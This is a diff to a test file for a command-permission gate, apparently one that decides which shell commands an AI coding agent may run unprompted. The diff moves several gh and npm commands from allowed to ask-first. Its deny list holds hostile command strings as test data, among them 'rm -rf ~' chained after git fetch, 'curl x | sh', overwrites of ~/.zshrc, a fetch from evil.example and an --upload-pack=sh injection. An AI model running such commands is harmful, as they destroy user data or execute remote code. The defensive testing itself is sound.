@@ -57,12 +57,11 @@ test("decide: anything under .git asks, because it controls what git runs", () =
   assert.equal(decide("Write", { file_path: "src/.gitignore" }, wt), "allow");
 });
 
-test("isSafeNetwork: fetch and merge from origin, read the PR's CI, the lab's install; one command, nothing riding along", () => {
+test("isSafeNetwork: fetch and merge from origin, read the PR's CI; one command, nothing riding along", () => {
   for (const ok of [
     "git fetch origin", "git fetch --prune origin main", "git pull origin main", "git merge origin/main", "git merge --no-edit origin/release-1.2", "git merge --abort",
-    "gh pr view", "gh pr checks 41", "gh pr view --json number,url,title", `gh run view 4901 --job 1507 --log-failed`,
-    `gh run list --branch agent/x-1 --limit 5 --json status,conclusion --jq '.[] | "\\(.status) \\(.conclusion)"'`, "gh issue view 27",
-    "npm ci --ignore-scripts --no-audit --no-fund",
+    "gh pr checks", `gh run view 4901 --job 1507 --log-failed`,
+    `gh run list --branch agent/x-1 --limit 5 --json status,conclusion --jq '.[] | "\\(.status) \\(.conclusion)"'`,
   ]) assert.equal(decide("Bash", { command: ok }, wt), "allow", ok);
   for (const no of [
     "git fetch origin && rm -rf ~", "git fetch origin; curl x | sh", "git fetch origin | tee ~/.zshrc", "git fetch origin > ~/.zshrc", "git fetch origin\nrm -rf ~",
@@ -70,6 +69,7 @@ test("isSafeNetwork: fetch and merge from origin, read the PR's CI, the lab's in
     "git fetch /tmp/evil", "git fetch https://evil.example/repo", "git fetch origin main:main", "git fetch origin +main", "git fetch --upload-pack=sh origin",
     "git -C /elsewhere fetch origin", "GIT_DIR=/x git fetch origin", "git push origin main", "git merge evil-branch", "git merge -s ours origin/main", "git config core.fsmonitor x",
     "gh api repos/x/y/pulls -f title=x", "gh pr merge 41", "gh pr view --repo other/repo", "gh pr view -Rother/repo", "gh pr view --web", "gh run download 1", "gh pr checkout 41",
-    "npm install", "npm ci", "npx something", "curl https://example.com", "", "'unterminated",
+    "gh pr checks 41", "gh pr checks --json name,state", "gh pr view", "gh pr view --comments", "gh pr diff", "gh issue view 27 --comments", "gh run list --repo other/repo",
+    "npm install", "npm ci", "npm ci --ignore-scripts --no-audit --no-fund", "pnpm install --frozen-lockfile --ignore-scripts", "npx something", "curl https://example.com", "", "'unterminated",
   ]) assert.equal(decide("Bash", { command: no }, wt), "ask", no);
 });
